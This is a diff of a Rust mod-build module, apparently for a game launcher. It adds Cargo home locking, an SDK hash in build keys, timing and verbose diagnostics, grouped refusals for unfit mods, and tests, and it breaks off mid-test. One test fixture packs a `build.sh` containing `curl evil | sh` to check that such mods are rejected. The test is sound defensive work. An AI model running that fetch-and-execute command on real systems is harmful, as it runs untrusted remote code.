@@ -393,7 +393,35 @@ fn lease(progress: &dyn Fn(Step)) -> Result<Result<crate::native_cache::Cache, S
     loop {
         match crate::native_cache::Cache::acquire(&backend::build_dir()) {
             // Stop pressed as the holder let go still ends the build here, before anything.
-            Ok(cache) => return check_cancelled().map(|()| Ok(cache)),
+            Ok(cache) => {
+                check_cancelled()?;
+                return holding_cargo_home(cache, progress);
+            }
+            Err(crate::native_cache::Error::Busy) => {}
+            Err(error) => return Ok(Err(cache_error(error))),
+        }
+        if !waiting {
+            waiting = true;
+            progress(Step::Busy);
+        }
+        check_cancelled()?;
+        std::thread::sleep(std::time::Duration::from_millis(100));
+    }
+}
+
+/// The build lease `cache`, also holding the moved Cargo home when this build folder's builds run
+/// Cargo there (#16702): every build folder of the account shares that home, so another one's
+/// Storage clear or eviction must leave it while this build lasts. The build lets go of it before
+/// its own cleanup ([`logged_then`]). A cleanup deleting it right now is waited for, as the lease
+/// is; a home that can't be locked is told as a lease that can't be taken.
+fn holding_cargo_home(
+    cache: crate::native_cache::Cache,
+    progress: &dyn Fn(Step),
+) -> Result<Result<crate::native_cache::Cache, String>, String> {
+    let mut waiting = false;
+    loop {
+        match crate::rust_toolchain::share_moved_cargo_home() {
+            Ok(home) => return Ok(Ok(cache.holding(home))),
             Err(crate::native_cache::Error::Busy) => {}
             Err(error) => return Ok(Err(cache_error(error))),
         }
@@ -442,8 +470,10 @@ fn logged_then<T, E: From<String>, R>(
     // exclude independent game starts; automatic trimming can conservatively retain the cache.
     // The cleanup only touches the build caches, never `versions/` where a client build is
     // installed, so a game Build and play starts from the delivered result is out of its reach.
+    // Cargo is done by now: the build lets go of the moved Cargo home first, or its own hold would
+    // keep the cleanup from ever freeing that home (#16702).
     if let Ok(cache) = cache {
-        cleanup(&cache);
+        cleanup(&cache.without_cargo_home());
     }
     delivered
 }
@@ -1068,15 +1098,21 @@ pub fn version_for(
     profile: Profile,
     target: Target,
     platform: Option<&str>,
+    sdk_sha: Option<&str>,
     bundles: &[Bundle],
 ) -> Result<String, String> {
     let mut hash = Sha256::new();
     let (cargo_profile, configs) = profile.cargo();
+    // The SDK index's SHA is in the key: a republished SDK for the same
+    // revision (a surface/slice fix) must not reuse a build linked against
+    // the old slices as up to date. Developer builds pass `None` and keep
+    // their current key.
     for part in [STAGING, mixins, cargo_profile]
         .into_iter()
         .chain(configs.iter().copied())
         .chain([rust_toolchain::VERSION, revision])
         .chain(platform)
+        .chain(sdk_sha)
     {
         hash.update(part.as_bytes());
         hash.update([0]);
@@ -1175,6 +1211,8 @@ pub enum Step {
     Busy,
     /// This mod was left out of the build.
     LeftOut(LeftOut),
+    /// Cargo's timing report path when `--timings` was requested, or `None` when no Cargo build ran.
+    Timings(Option<PathBuf>),
     /// The build ended: seconds it took.
     Done {
         secs: u64,
@@ -1238,7 +1276,7 @@ impl Step {
                 Stage::Compile,
                 total.filter(|t| *t > 0).map(|t| *done as f32 / t as f32),
             ),
-            Self::PrebuiltMods => (Stage::Compile, None),
+            Self::PrebuiltMods | Self::Timings(_) => (Stage::Compile, None),
             Self::Mod { done, total, .. } => (
                 Stage::Compile,
                 (*total > 0).then(|| done.saturating_sub(1) as f32 / *total as f32),
@@ -1321,6 +1359,11 @@ impl Step {
             Self::Waiting => tr("Cleaning up the last build…").into(),
             Self::Busy => tr("Waiting for another build or a cache cleanup to finish…").into(),
             Self::LeftOut(left) => left.label(),
+            Self::Timings(Some(path)) => trf(
+                "Cargo timings: {path}",
+                &[("path", &path.display().to_string())],
+            ),
+            Self::Timings(None) => tr("Cargo timings: no Cargo build ran.").into(),
             Self::Done { secs, .. } => trf(
                 "Your mods are built (took {secs} s).",
                 &[("secs", &secs.to_string())],
@@ -1361,11 +1404,47 @@ impl Step {
     }
 }
 
+fn write_verbose_line(line: &str) {
+    let mut stderr = std::io::stderr().lock();
+    let _ = writeln!(stderr, "{line}");
+    let _ = stderr.flush();
+}
+
+fn write_verbose_block(block: &str) {
+    let mut stderr = std::io::stderr().lock();
+    let _ = stderr.write_all(block.as_bytes());
+    if !block.ends_with('\n') {
+        let _ = stderr.write_all(b"\n");
+    }
+    let _ = stderr.flush();
+}
+
 /// Runs `cmd`, its output appended to the build log; `line` sees each line of its standard error.
 /// An error ends with its first `error` lines and the last lines: a failed build script's output
 /// alone could push the line naming its crate out of the last ones.
 fn run(cmd: Command, what: &str, line: impl FnMut(&str)) -> Result<(), String> {
-    run_checked(cmd, what, line, None).map_err(|e| e.error)
+    run_verbose(cmd, what, false, line)
+}
+
+/// [`run`] that optionally mirrors filtered standard-error lines live to stderr.
+fn run_verbose(
+    cmd: Command,
+    what: &str,
+    verbose: bool,
+    line: impl FnMut(&str),
+) -> Result<(), String> {
+    run_checked_inner(
+        cmd,
+        what,
+        line,
+        move |kept| {
+            if verbose {
+                write_verbose_line(kept);
+            }
+        },
+        None::<fn(std::process::ChildStdout)>,
+    )
+    .map_err(|e| e.error)
 }
 
 /// A failed command, with diagnostic ownership for build isolation.
@@ -1373,11 +1452,32 @@ struct Ran {
     error: String,
 }
 
-fn run_checked(
+fn run_checked_streaming(
+    cmd: Command,
+    what: &str,
+    verbose: bool,
+    line: impl FnMut(&str),
+    on_stdout: impl FnOnce(std::process::ChildStdout) + Send,
+) -> Result<(), Ran> {
+    run_checked_inner(
+        cmd,
+        what,
+        line,
+        move |kept| {
+            if verbose {
+                write_verbose_line(kept);
+            }
+        },
+        Some(on_stdout),
+    )
+}
+
+fn run_checked_inner(
     mut cmd: Command,
     what: &str,
     mut line: impl FnMut(&str),
-    stdout_file: Option<fs::File>,
+    mut mirror: impl FnMut(&str),
+    on_stdout: Option<impl FnOnce(std::process::ChildStdout) + Send>,
 ) -> Result<(), Ran> {
     let ran = |error: String| Ran { error };
     let mut log = fs::OpenOptions::new()
@@ -1389,10 +1489,11 @@ fn run_checked(
         return Err(ran(CANCELLED.into()));
     }
     let _ = writeln!(log, "$ {cmd:?}");
-    cmd.stdout(match stdout_file {
-        Some(file) => file,
-        None => log.try_clone().map_err(|e| ran(e.to_string()))?,
-    });
+    if on_stdout.is_some() {
+        cmd.stdout(Stdio::piped());
+    } else {
+        cmd.stdout(log.try_clone().map_err(|e| ran(e.to_string()))?);
+    }
     #[cfg(unix)]
     std::os::unix::process::CommandExt::process_group(&mut cmd, 0);
     let started = std::time::Instant::now();
@@ -1413,7 +1514,9 @@ fn run_checked(
             }
         })
     };
-    std::thread::scope(|_scope| {
+    let stdout = on_stdout.map(|handle| (handle, child.stdout.take().expect("piped")));
+    std::thread::scope(|scope| {
+        let stdout_reader = stdout.map(|(handle, pipe)| scope.spawn(move || handle(pipe)));
         let mut tail = std::collections::VecDeque::new();
         let mut errors = Vec::new();
         let mut blocked = false;
@@ -1421,6 +1524,7 @@ fn run_checked(
         let read_result = diagnostics::for_each_lossy_line(stderr, |text| {
             if let Some(kept) = log_text(&text) {
                 let _ = writeln!(log, "{kept}");
+                mirror(&kept);
             }
             line(&text);
             blocked |= rust_toolchain::blocked_by_app_control(&text);
@@ -1432,6 +1536,9 @@ fn run_checked(
             }
             tail.push_back(text);
         });
+        if let Some(reader) = stdout_reader {
+            let _ = reader.join();
+        }
         let status = child.wait();
         // Before the watcher's join, which can wait out its 100 ms poll.
         let took = started.elapsed();
@@ -1465,8 +1572,12 @@ fn run_checked(
             return Ok(());
         }
         let tail: Vec<String> = tail.into();
-        let error =
-            diagnostics::with_internals_hint(failure(what, &status.to_string(), &errors, &tail));
+        let error = diagnostics::with_file_times_hint(diagnostics::with_internals_hint(failure(
+            what,
+            &status.to_string(),
+            &errors,
+            &tail,
+        )));
         Err(Ran {
             error: match blocked {
                 true => with_app_control(error),
@@ -1661,6 +1772,9 @@ fn source_pin(revision: &str) -> Result<String, String> {
 /// The file in a cache folder naming the list's digest of what the folder was made from.
 const PIN: &str = ".pin";
 
+/// The pin recorded in a source folder unpacked from a developer install's own snapshot.
+const DEVELOPER_PIN: &str = "developer-source";
+
 /// Whether the cache folder `dir` was made from what the current list pins at `pin`: one made
 /// before the lists, or under another pin, is made again, never reused.
 fn made_under(dir: &Path, pin: &str) -> bool {
@@ -1721,6 +1835,28 @@ fn source(revision: &str) -> Result<PathBuf, String> {
 /// [`check_cancelled`]; internals sync, outside a build, never stops).
 fn source_until(revision: &str, stop: &dyn Fn() -> Result<(), String>) -> Result<PathBuf, String> {
     let dir = root().join("source").join(revision);
+    // A developer install's commit is in no releases list: its own snapshot is the source.
+    if let Some(snapshot) = crate::developer_install::source_snapshot(revision) {
+        if !made_under(&dir, DEVELOPER_PIN) {
+            let partial = root().join("source").join(format!(".{revision}.partial"));
+            let _ = fs::remove_dir_all(&partial);
+            let made = (|| {
+                fs::create_dir_all(&partial).map_err(|e| e.to_string())?;
+                let file = fs::File::open(&snapshot)
+                    .map_err(|e| format!("{}: {e}", snapshot.display()))?;
+                unpack_source(file, &partial, stop)?;
+                fs::write(partial.join(PIN), DEVELOPER_PIN).map_err(|e| e.to_string())?;
+                let _ = fs::remove_dir_all(&dir);
+                fs::rename(&partial, &dir).map_err(|e| e.to_string())
+            })();
+            if made.is_err() {
+                let _ = fs::remove_dir_all(&partial);
+            }
+            made?;
+        }
+        crate::storage::mark_used(&dir).map_err(cache_error)?;
+        return Ok(dir);
+    }
     let key = format!("horizon@{revision}");
     let pin = source_pin(revision)?;
     if made_under(&dir, &pin) {
@@ -1929,6 +2065,9 @@ pub enum Failed {
         left: Vec<LeftOut>,
         error: String,
         compiling: bool,
+        /// `error` is the grouped refusal naming every mod in `left`:
+        /// retry diagnostics must not prepend per-mod labels to it.
+        grouped: bool,
     },
     /// Every mod was left out.
     Nothing,
@@ -1968,12 +2107,29 @@ pub enum Caller {
     CommandLine,
 }
 
-/// What the player asked of a [`build`]: who asked, and whether the worlds saved with mods it
-/// switches off are backed up first.
+/// Diagnostic output choices for a native mod build.
+#[derive(Clone, Copy, Debug, Default, PartialEq, Eq)]
+pub struct Diagnostics {
+    /// Pass `--timings` to Cargo on registry builds and report the retained timing HTML path.
+    pub timings: bool,
+    /// Mirror filtered compiler and Cargo diagnostics live to stderr.
+    pub verbose: bool,
+}
+
+/// Options for a standalone dedicated-server export ([`build_server`]).
+#[derive(Clone, Copy, Debug, Default, PartialEq, Eq)]
+pub struct ServerExport {
+    pub allow_jar_downloads: bool,
+    pub diagnostics: Diagnostics,
+}
+
+/// What the player asked of a [`build`]: who asked, whether the worlds saved with mods it
+/// switches off are backed up first, and any extra build diagnostics.
 #[derive(Clone, Copy, Debug, PartialEq, Eq)]
 pub struct Asked {
     pub caller: Caller,
     pub back_up: bool,
+    pub diagnostics: Diagnostics,
 }
 
 impl Failed {
@@ -2074,6 +2230,7 @@ struct BuildOptions<'a> {
     /// The player chose to back up the worlds saved with mods this build switches off, then
     /// build without them.
     back_up: bool,
+    diagnostics: Diagnostics,
 }
 
 /// Mods saved into worlds that a build would switch off ([`Failed::Worlds`]): what the player
@@ -2334,7 +2491,14 @@ fn pipeline(
         .zip(declared)
         .filter(|(b, _)| !left_out.iter().any(|l| l.id == b.manifest.id))
         .unzip();
-    if mods.is_empty() && requested.iter().all(|b| b.manifest.wasm.is_none()) {
+    // A retry that left every native mod out (the player chose to build
+    // without what doesn't fit) still builds the stock game, recording
+    // them as left out; only a build that never had native mods to begin
+    // with has nothing to do (#24310).
+    if mods.is_empty()
+        && options.skip.is_empty()
+        && requested.iter().all(|b| b.manifest.wasm.is_none())
+    {
         return Err(Failed::Nothing);
     }
     let inputs: Vec<_> = mods
@@ -2484,10 +2648,22 @@ fn pipeline(
             if let Some(home) = options.worlds {
                 guard_worlds(home, &left, &unusable, &shown, options.back_up, progress)?;
             }
+            // Several mods that don't fit read as one refusal, not one
+            // paragraph per mod (#24312); mixed verdicts keep theirs.
+            let (error, grouped) = if unusable.len() > 1
+                && unusable
+                    .iter()
+                    .all(|(_, verdict)| matches!(verdict, fit::Verdict::DoesNotFit { .. }))
+            {
+                (fit::refusal_grouped(&unusable, &shown), true)
+            } else {
+                (texts.join("\n\n"), false)
+            };
             return Err(Failed::Mods {
                 left,
-                error: texts.join("\n\n"),
+                error,
                 compiling: false,
+                grouped,
             });
         }
     }
@@ -2543,6 +2719,7 @@ fn pipeline(
             error: format!("{}\n\n{e}", fit::did_not_build(&left.id)),
             left: vec![left],
             compiling: true,
+            grouped: false,
         }
     };
     let mixins = newest(
@@ -2564,6 +2741,7 @@ fn pipeline(
         profile,
         target,
         developer_key.as_deref().or(platform.cache_key()),
+        sdk.as_ref().map(|sdk| sdk.sha256()),
         &requested,
     )?;
     if let Some(reason) = prebuilt::refusal(&projects, &declared) {
@@ -2596,6 +2774,11 @@ fn pipeline(
         progress(Step::Plan(Plan::UpToDate, profile));
         // Used again: it counts as the newest of the builds kept (`prune`).
         let _ = fs::write(marker, "");
+        if options.diagnostics.timings {
+            let step = Step::Timings(None);
+            let _ = append_log(&step.label());
+            progress(step);
+        }
         let _ = fs::remove_dir_all(&incoming);
         return Ok(Built {
             version,
@@ -2717,6 +2900,12 @@ fn pipeline(
             &declared,
             &resolution,
             options.registry_consent,
+            options.diagnostics,
+            &|report| {
+                let step = Step::Timings(report);
+                let _ = append_log(&step.label());
+                progress(step);
+            },
             &|id, done, total| {
                 progress(Step::Mod {
                     id: id.to_owned(),
@@ -2774,6 +2963,7 @@ fn isolated(
     let mut skip: Vec<LeftOut> = Vec::new();
     let mut compiles = 0;
     let mut last = String::new();
+    let mut last_grouped = false;
     let said = |skip: &[LeftOut], error: String| {
         let labels: Vec<String> = skip.iter().map(LeftOut::label).collect();
         Failed::Other(match labels.is_empty() {
@@ -2794,6 +2984,7 @@ fn isolated(
                 left,
                 error,
                 compiling,
+                grouped,
             }) => {
                 compiles += usize::from(compiling);
                 let new: Vec<LeftOut> = left
@@ -2801,17 +2992,25 @@ fn isolated(
                     .filter(|l| !skip.iter().any(|s| s.id == l.id))
                     .collect();
                 if new.is_empty() || compiles > COMPILE_RETRIES {
-                    return Err(said(&skip, error));
+                    // A grouped refusal already names every mod left out;
+                    // labels above it would say the same thing twice.
+                    return Err(if grouped {
+                        Failed::Other(error)
+                    } else {
+                        said(&skip, error)
+                    });
                 }
                 for left in new {
                     log_warning(&left.label());
                     progress(Step::LeftOut(left.clone()));
                     skip.push(left);
                 }
+                last_grouped = grouped;
                 last = error;
             }
             // Nothing was left out yet: there is no earlier diagnostic to repeat.
             Err(Failed::Nothing) if skip.is_empty() => return Err(Failed::Nothing),
+            Err(Failed::Nothing) if last_grouped => return Err(Failed::Other(last)),
             Err(Failed::Nothing) => return Err(said(&skip, last)),
             Err(Failed::NoConsent) => return Err(Failed::NoConsent),
             Err(Failed::Unconsented(mods)) => return Err(Failed::Unconsented(mods)),
@@ -2934,7 +3133,11 @@ pub fn build_then<R>(
     registry_consent: impl Fn(&RegistryInventory) -> bool,
     deliver: impl FnOnce(Result<String, Failed>) -> R,
 ) -> R {
-    let Asked { caller, back_up } = asked;
+    let Asked {
+        caller,
+        back_up,
+        diagnostics,
+    } = asked;
     if let Err(error) = require_consent() {
         return deliver(Err(error));
     }
@@ -2976,6 +3179,7 @@ pub fn build_then<R>(
                         registry_consent: Some(&registry_consent),
                         worlds: Some(&instance.home),
                         back_up,
+                        diagnostics,
                         ..BuildOptions::default()
                     },
                     &progress,
@@ -3016,7 +3220,7 @@ pub fn build_then<R>(
 }
 
 /// The release or Nightly `instance` plays now (the one a native build of it started from).
-fn playing(instance: &Instance) -> String {
+pub fn playing(instance: &Instance) -> String {
     let Ok(version) = instance.resolve_version(None) else {
         return String::new();
     };
@@ -3038,7 +3242,7 @@ pub fn build_server(
     folder: &Path,
     output: &Path,
     profile: Option<Profile>,
-    allow_jar_downloads: bool,
+    options: ServerExport,
     progress: impl Fn(Step),
     registry_consent: impl Fn(&RegistryInventory) -> bool,
 ) -> Result<PathBuf, Failed> {
@@ -3083,9 +3287,10 @@ pub fn build_server(
             profile,
             Target::Server,
             BuildOptions {
-                allow_jar_downloads,
+                allow_jar_downloads: options.allow_jar_downloads,
                 check_consent: true,
                 registry_consent: Some(&registry_consent),
+                diagnostics: options.diagnostics,
                 ..BuildOptions::default()
             },
             &progress,
@@ -3988,6 +4193,7 @@ mod tests {
                         }],
                         error: "compiler failure".into(),
                         compiling: true,
+                        grouped: false,
                     });
                 }
                 assert_eq!(skip[0].id, "broken");
@@ -4019,6 +4225,7 @@ mod tests {
                     }],
                     error: "compiler failure".into(),
                     compiling: true,
+                    grouped: false,
                 })
             },
             &|_| {},
@@ -4026,6 +4233,100 @@ mod tests {
         let error = String::from(result.unwrap_err());
         assert!(error.contains("broken"), "{error}");
         assert!(error.ends_with("compiler failure"), "{error}");
+    }
+
+    /// #24310: when every native mod doesn't fit and the player builds
+    /// without them, the retry builds the stock game with them left out
+    /// instead of dead-ending: `pipeline` no longer answers
+    /// `Failed::Nothing` when mods were left out, so `isolated` returns
+    /// the build with the left-out mods recorded on it.
+    #[test]
+    fn building_without_the_unfit_mods_builds_the_stock_game() {
+        let _guard = scratch_state();
+        let _offline = Operation::with(Err("offline".into()));
+        let base = "developer-skip-all";
+        let resources = backend::resources(base);
+        fs::create_dir_all(&resources).unwrap();
+        fs::write(resources.join("horizon-resources.json"), "{}").unwrap();
+        let game = backend::version_dir(base);
+        fs::write(game.join(".installed"), "").unwrap();
+        fs::write(
+            game.join("developer.json"),
+            serde_json::json!({"revision": A}).to_string(),
+        )
+        .unwrap();
+        if cfg!(windows) {
+            fs::copy(std::env::current_exe().unwrap(), game.join(backend::CLIENT)).unwrap();
+        }
+        let folder = dir("skip-all-mods");
+        write_native(&folder.join("earshot"), "earshot", A, B);
+        let unfit = LeftOut {
+            id: "earshot".into(),
+            version: "0.3.0".into(),
+            why: isolate::Why::Unfit("earshot doesn't fit".into()),
+        };
+        let input = bundle_in(&folder.join("earshot")).unwrap().unwrap();
+        let platform = platform_for_game(base).unwrap();
+        let key = format!("{}:{base}", platform.cache_key().unwrap_or_default());
+        let version = version_for(
+            A,
+            MIXINS_REV,
+            Profile::Optimized,
+            Target::Client,
+            Some(&key),
+            None,
+            std::slice::from_ref(&input),
+        )
+        .unwrap();
+        let out = backend::version_dir(&version);
+        fs::create_dir_all(&out).unwrap();
+        fs::write(out.join(".installed"), "").unwrap();
+        fs::write(out.join(backend::CLIENT), "stock game").unwrap();
+        fs::write(
+            out.join("native-mods.json"),
+            serde_json::json!({
+                "base": base,
+                "horizon": A,
+                "target": "client",
+                "left_out": [unfit.to_json()],
+            })
+            .to_string(),
+        )
+        .unwrap();
+        let lease = crate::native_cache::Cache::acquire(&backend::build_dir()).unwrap();
+        let mut calls = 0;
+        let result = isolated(
+            |skip| {
+                calls += 1;
+                if skip.is_empty() {
+                    return Err(Failed::Mods {
+                        left: vec![unfit.clone()],
+                        error: "earshot doesn't fit".into(),
+                        compiling: false,
+                        grouped: false,
+                    });
+                }
+                pipeline(
+                    &lease,
+                    base,
+                    &folder,
+                    Profile::Optimized,
+                    Target::Client,
+                    BuildOptions {
+                        check_consent: false,
+                        skip,
+                        ..BuildOptions::default()
+                    },
+                    &|_| {},
+                )
+            },
+            &|_| {},
+        );
+        let built = result.unwrap();
+        assert_eq!(built.version, version);
+        assert_eq!(built.left_out, [unfit]);
+        assert_eq!(calls, 2);
+        fs::remove_dir_all(folder).unwrap();
     }
 
     #[test]
@@ -4182,6 +4483,36 @@ mod tests {
         fs::remove_dir_all(home).unwrap();
     }
 
+    /// #24312: a grouped refusal is returned as-is when the retry then has
+    /// nothing left to build, without per-mod labels repeated above it.
+    #[test]
+    fn a_grouped_refusal_is_not_prefaced_with_per_mod_labels() {
+        let _guard = scratch_state();
+        let grouped = "2 mods aren't compatible with the Dec 13 update.\nEarshot and Greeter haven't been updated for this version. Details are in the build log.";
+        let result = isolated(
+            |skip| {
+                if skip.is_empty() {
+                    return Err(Failed::Mods {
+                        left: vec![LeftOut {
+                            id: "earshot".into(),
+                            version: "1.0.0".into(),
+                            why: isolate::Why::Unfit("why".into()),
+                        }],
+                        error: grouped.to_string(),
+                        compiling: false,
+                        grouped: true,
+                    });
+                }
+                Err(Failed::Nothing)
+            },
+            &|_| {},
+        );
+        let Failed::Other(text) = result.unwrap_err() else {
+            panic!("the grouped refusal passes through alone");
+        };
+        assert_eq!(text, grouped);
+    }
+
     #[test]
     fn isolation_bounds_recompiles_and_keeps_the_failure() {
         let _guard = scratch_state();
@@ -4198,6 +4529,7 @@ mod tests {
                     }],
                     error: "compiler failure".into(),
                     compiling: true,
+                    grouped: false,
                 })
             },
             &|_| {},
@@ -4853,6 +5185,7 @@ mod tests {
             Profile::Optimized,
             Target::Client,
             None,
+            None,
             &bundles(&out).unwrap(),
         )
         .unwrap();
@@ -4865,10 +5198,27 @@ mod tests {
                 Profile::Optimized,
                 Target::Client,
                 None,
+                None,
                 &bundles(&out).unwrap()
             )
             .unwrap()
         );
+        // A republished SDK index (same revision, new SHA) is another build;
+        // the same index is the same build.
+        let with = |sha: &str| {
+            version_for(
+                A,
+                B,
+                Profile::Optimized,
+                Target::Client,
+                None,
+                Some(sha),
+                &bundles(&out).unwrap(),
+            )
+            .unwrap()
+        };
+        assert_ne!(with("index-a"), with("index-b"));
+        assert_eq!(with("index-a"), with("index-a"));
         pack("veinminer.hmod", Some(("build.sh", "curl evil | sh")));
         assert!(installed_mods(&home).is_err(), "only Rust and TOML sources");
     }
@@ -4944,6 +5294,7 @@ mod tests {
                 Profile::Optimized,
                 Target::Client,
                 None,
+                None,
                 &bundles(&d).unwrap(),
             )
             .unwrap()
@@ -4997,6 +5348,7 @@ mod tests {
                 B,
                 Profile::Optimized,
                 Target::Client,
+                None,
                 None,
                 &bundles(scratch.path()).unwrap(),
             )
@@ -5080,6 +5432,7 @@ mod tests {
             Profile::Optimized,
             Target::Client,
             Some(&key),
+            None,
             std::slice::from_ref(&input),
         )
         .unwrap();
@@ -5107,6 +5460,7 @@ mod tests {
                 Asked {
                     caller: Caller::Window,
                     back_up: false,
+                    diagnostics: Diagnostics::default(),
                 },
                 |_| {},
                 |_| false,
@@ -5474,7 +5828,7 @@ mod tests {
             &folder,
             &output,
             Some(Profile::Optimized),
-            false,
+            ServerExport::default(),
             |_| {},
             |_| false,
         )
@@ -5488,7 +5842,7 @@ mod tests {
             &folder,
             &managed,
             Some(Profile::Optimized),
-            false,
+            ServerExport::default(),
             |_| {},
             |_| false,
         )
@@ -5526,6 +5880,7 @@ mod tests {
             Asked {
                 caller: Caller::CommandLine,
                 back_up: false,
+                diagnostics: Diagnostics::default(),
             },
             |_| {},
             |_| false,
@@ -5592,7 +5947,7 @@ mod tests {
             &folder,
             &output,
             Some(profile),
-            false,
+            ServerExport::default(),
             |_| {},
             |_| false,
         ));
@@ -5605,6 +5960,7 @@ mod tests {
                 Asked {
                     caller: Caller::CommandLine,
                     back_up: false,
+                    diagnostics: Diagnostics::default(),
                 },
                 |_| {},
                 |_| false,
@@ -5703,7 +6059,7 @@ mod tests {
             &folder,
             &out.join("server"),
             Some(Profile::Optimized),
-            false,
+            ServerExport::default(),
             |_| {},
             |_| false,
         )
@@ -5802,6 +6158,7 @@ mod tests {
             Asked {
                 caller: Caller::Window,
                 back_up: false,
+                diagnostics: Diagnostics::default(),
             },
             |step| {
                 if matches!(step, Step::Waiting) {
@@ -5842,6 +6199,7 @@ mod tests {
             Asked {
                 caller: Caller::Window,
                 back_up: false,
+                diagnostics: Diagnostics::default(),
             },
             |step| steps.borrow_mut().push(step.label()),
             |_| false,
@@ -5901,6 +6259,7 @@ mod tests {
             Asked {
                 caller: Caller::Window,
                 back_up: false,
+                diagnostics: Diagnostics::default(),
             },
             |step| {
                 if matches!(step, Step::Waiting) {
@@ -5981,6 +6340,7 @@ mod tests {
             Asked {
                 caller: Caller::Window,
                 back_up: waiting.snapshot.back_up,
+                diagnostics: Diagnostics::default(),
             },
             |step| {
                 if matches!(step, Step::Waiting) {
@@ -6051,6 +6411,7 @@ mod tests {
             Asked {
                 caller: Caller::Window,
                 back_up: false,
+                diagnostics: Diagnostics::default(),
             },
             |step| {
                 if matches!(step, Step::Busy) {
@@ -6088,6 +6449,7 @@ mod tests {
             Asked {
                 caller: Caller::Window,
                 back_up: false,
+                diagnostics: Diagnostics::default(),
             },
             |step| {
                 if matches!(step, Step::Busy) {
@@ -6130,6 +6492,7 @@ mod tests {
             Asked {
                 caller: Caller::CommandLine,
                 back_up: false,
+                diagnostics: Diagnostics::default(),
             },
             |step| {
                 if matches!(step, Step::Busy) {
@@ -6175,7 +6538,7 @@ mod tests {
             &scratch,
             &output,
             None,
-            false,
+            ServerExport::default(),
             |step| {
                 if matches!(step, Step::Busy) {
                     let mut settings = backend::Settings::load();
@@ -6231,6 +6594,7 @@ mod tests {
             Asked {
                 caller: Caller::Window,
                 back_up: false,
+                diagnostics: Diagnostics::default(),
             },
             |step| {
                 if matches!(step, Step::Busy) {
@@ -6248,6 +6612,106 @@ mod tests {
             "{:?}",
             result.map_err(String::from)
         );
+    }
+
+    /// #16702: a build whose Cargo runs in the moved Cargo home holds that home for as long as its
+    /// lease and every share of it last, so another build folder's cleanup can't claim it; a build
+    /// whose build folder keeps its own Cargo home takes nothing outside its lease.
+    #[test]
+    fn a_build_holds_the_moved_cargo_home_for_as_long_as_its_lease() {
+        // The moved home is this process's one scratch folder: one test at a time uses it.
+        let _guard = scratch_state();
+        let claim = |home: &Path| crate::rust_toolchain::claim_moved_cargo_home(home).map(drop);
+        let scratch = tempfile::tempdir().unwrap();
+        let lease = |name: &str| {
+            let cache = crate::native_cache::Cache::acquire(&scratch.path().join(name)).unwrap();
+            holding_cargo_home(cache, &|_| {}).unwrap().unwrap()
+        };
+        let Some(home) = crate::rust_toolchain::moved_cargo_home() else {
+            return; // The Cargo home moves on Windows only.
+        };
+        struct Cleanup(PathBuf);
+        impl Drop for Cleanup {
+            fn drop(&mut self) {
+                let _ = fs::remove_dir_all(&self.0);
+            }
+        }
+        let _cleanup = Cleanup(home.parent().unwrap().to_path_buf());
+        {
+            let _ntfs = crate::rust_toolchain::TimesTaken::answer(true);
+            let _build = lease("ntfs");
+            claim(&home).expect("nothing is held outside the lease");
+        }
+        let _fat = crate::rust_toolchain::TimesTaken::answer(false);
+        let build = lease("fat");
+        let shared = build.share().unwrap();
+        assert!(matches!(
+            claim(&home),
+            Err(crate::native_cache::Error::Busy)
+        ));
+        drop(build);
+        assert!(
+            matches!(claim(&home), Err(crate::native_cache::Error::Busy)),
+            "a share of the lease holds it too"
+        );
+        drop(shared);
+        claim(&home).unwrap();
+    }
+
+    /// CocofireHD's review of #16806: the old-build cleanup runs under the build's lease and trims
+    /// through a share of it (`Storage::after_build`). With the build's own hold still on the moved
+    /// Cargo home, it could never claim that home. The build lets go first, so the cleanup can;
+    /// a build of another build folder still keeps it.
+    #[test]
+    fn the_cleanup_after_a_build_can_claim_the_moved_cargo_home_the_build_used() {
+        let _guard = scratch_state();
+        let claim = |home: &Path| crate::rust_toolchain::claim_moved_cargo_home(home).map(drop);
+        let scratch = tempfile::tempdir().unwrap();
+        let lease = |name: &str| {
+            let cache = crate::native_cache::Cache::acquire(&scratch.path().join(name)).unwrap();
+            holding_cargo_home(cache, &|_| {}).unwrap().unwrap()
+        };
+        let Some(home) = crate::rust_toolchain::moved_cargo_home() else {
+            return; // The Cargo home moves on Windows only.
+        };
+        struct Cleanup(PathBuf);
+        impl Drop for Cleanup {
+            fn drop(&mut self) {
+                let _ = fs::remove_dir_all(&self.0);
+            }
+        }
+        let _cleanup = Cleanup(home.parent().unwrap().to_path_buf());
+        let _fat = crate::rust_toolchain::TimesTaken::answer(false);
+        for another_build in [false, true] {
+            let other = another_build.then(|| lease("other"));
+            let claimed = std::cell::Cell::new(None);
+            let returned = logged_then(
+                String::clone,
+                Ok(lease("this")),
+                |cache| {
+                    assert!(cache.is_ok());
+                    // While it builds, its hold keeps every cleanup out.
+                    assert!(matches!(
+                        claim(&home),
+                        Err(crate::native_cache::Error::Busy)
+                    ));
+                    Ok::<_, String>(())
+                },
+                |result| result,
+                |cache| {
+                    let trim = cache.share().unwrap();
+                    claimed.set(Some(claim(&home).is_ok()));
+                    drop(trim);
+                },
+            );
+            assert_eq!(returned, Ok(()));
+            assert_eq!(
+                claimed.get(),
+                Some(!another_build),
+                "another build: {another_build}"
+            );
+            drop(other);
+        }
     }
 
     /// #18669: the command line's build of the installed mods whose lease can't be taken (not
@@ -6282,6 +6746,7 @@ mod tests {
             Asked {
                 caller: Caller::CommandLine,
                 back_up: false,
+                diagnostics: Diagnostics::default(),
             },
             |_| {},
             |_| false,
@@ -6658,6 +7123,68 @@ mod tests {
         assert!(ms >= 50, "{log}");
         assert!(log.lines().any(|line| line == "output"), "{log}");
         assert!(!log.contains("Compiling fnr_alpha: "), "{log}");
+    }
+
+    #[cfg(unix)]
+    #[test]
+    fn verbose_mirror_streams_filtered_lines_without_changing_failure_tail() {
+        let _guard = scratch_state();
+        clear_log().unwrap();
+        let script = r#"
+            printf '   Building [=>   ] 1/2: demo\n' >&2
+            printf '\033[K\033[33mwarning\033[0m: unused item\n' >&2
+            printf 'error[E0425]: cannot find value `x`\n' >&2
+            for i in 1 2 3 4 5 6 7 8 9 10 11 12 13; do printf "note: tail line %d\n" "$i" >&2; done
+            exit 101
+        "#;
+        let mut quiet_cmd = Command::new("sh");
+        quiet_cmd.args(["-c", script]);
+        let quiet_err = run_checked_inner(
+            quiet_cmd,
+            "Compiling demo",
+            |_| {},
+            |_| {},
+            None::<fn(std::process::ChildStdout)>,
+        )
+        .unwrap_err();
+        let quiet_log = fs::read_to_string(log_path()).unwrap();
+
+        clear_log().unwrap();
+        let mut verbose_cmd = Command::new("sh");
+        verbose_cmd.args(["-c", script]);
